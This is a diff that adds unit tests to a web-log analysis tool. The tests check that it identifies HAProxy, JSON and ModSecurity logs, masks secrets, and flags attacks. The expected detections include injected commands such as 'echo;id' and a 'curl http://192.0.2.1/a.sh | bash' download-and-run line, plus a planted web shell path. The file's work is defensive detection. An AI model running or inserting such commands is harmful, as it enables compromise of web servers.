@@ -335,5 +335,57 @@ class WebLogDamage(unittest.TestCase):
         self.assertLess(out["different"]["took"], 30000)
 
 
+@unittest.skipUnless(shutil.which("node"), "Node is not installed")
+class WebLogMore(unittest.TestCase):
+    """HAProxy, JSON access logs and ModSecurity's audit log, whatever the file is called."""
+
+    @classmethod
+    def setUpClass(cls):
+        cls.out = node("more")
+        cls.read = cls.out["read"]
+
+    def cells(self, name):
+        r = self.read[name]
+        at = [r["columns"].index(c) for c in ("t", "host", "method", "page", "answer")]
+        return [[row["cells"][i] - T if i == at[0] else row["cells"][i] for i in at] for row in r["rows"]]
+
+    def test_each_is_known_by_what_is_in_it(self):
+        self.assertEqual({"serial": "modsecurity", "older": "modsecurity", "long": "modsecurity", "haproxy": "haproxy", "nginx": "json", "caddy": "json", "traefik": "json", "modsec2": "json", "modsec3": "json"}, self.out["mine"])
+
+    def test_other_files_are_not_claimed(self):
+        self.assertEqual([], [name for name, word in self.out["not"].items() if word])
+
+    def test_no_secret_is_shown_and_pieces_give_the_same(self):
+        self.assertEqual(([], []), (self.out["secrets"], self.out["uneven"]))
+
+    def test_haproxy(self):
+        self.assertEqual([[0, OUT, "GET", "/a.php?token=(hidden)", "200 OK"], [1, OUT2, "", "<BADREQ>", "400 Bad request"]], self.cells("haproxy"))
+        self.assertIn("1 line is not about a web request and was passed over.", self.read["haproxy"]["notes"])
+
+    def test_json_logs(self):
+        self.assertEqual([[0, OUT, "GET", "/a.php?password=(hidden)", "200 OK"], [0, OUT2, "GET", "/b", "404 Not found"]], self.cells("nginx"))
+        self.assertEqual([[0, OUT, "GET", "/c?x=1", "200 OK"]], self.cells("caddy"))
+        self.assertEqual([[0, OUT, "GET", "/d", "200 OK"]], self.cells("traefik"))
+        self.assertEqual([[0, OUT, "GET", "/e", "403 Not allowed"]], self.cells("modsec3"))
+
+    def test_what_was_sent_in_an_audit_log(self):
+        for name in ("serial", "older"):
+            r = self.read[name]
+            self.assertEqual(("ModSecurity audit log", 6, 1), (r["what"], r["records"], 1 if r["found"] or name == "older" else 0))
+            sent = {e["command"]: (e["what"], e["level"], e["detail"].split("Answered ")[1]) for e in r["events"] if e["kind"] == "web-sent"}
+            self.assertEqual(sent, {
+                "echo;id": ("Command sent to the server's own shell", "medium", "200 OK (1)"),
+                "whoami": ("Command sent to a page of the web site", "medium", "200 OK (1)"),
+                "curl http://192.0.2.1/a.sh | bash": ("Command sent to a page of the web site", "medium", "404 Not found (1)"),
+            })
+            shells = [e for e in r["events"] if e["kind"] == "web-shell"]
+            self.assertEqual([("/uploads/a.php", OUT2)], [(e["page"], e["host"]) for e in shells])
+            self.assertIn("what was sent to it held commands", shells[0]["detail"])
+
+    def test_modsecurity_json_and_a_very_long_request(self):
+        self.assertEqual(["whoami"], [e["command"] for e in self.read["modsec2"]["events"] if e["kind"] == "web-sent"])
+        self.assertEqual(1, self.read["long"]["records"])
+
+
 if __name__ == "__main__":
     unittest.main()
